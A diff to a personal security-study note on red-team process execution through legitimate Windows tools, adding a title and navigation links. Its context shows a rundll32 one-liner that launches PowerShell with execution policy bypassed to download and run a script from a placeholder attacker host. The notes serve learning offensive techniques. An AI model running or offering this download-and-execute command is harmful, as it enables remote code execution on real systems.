@@ -1,3 +1,6 @@
+# file exec
+> 🏛️ [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
+
 hese techniques rely on **legitimate system tools** to spawn malicious processes.
 
 ---
@@ -119,3 +122,7 @@ Red teams abuse it to:
 ### Example: Executing PowerShell via Rundll32
 
 `rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();new ActiveXObject("WScript.Shell").Run("powershell -nop -exec bypass -c IEX (New-Object Net.WebClient).DownloadString('http://AttackBox_IP/script.ps1');");`
+
+---
+> [!INFO] 🗂️ Navigation
+> 🏛️ Home → [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
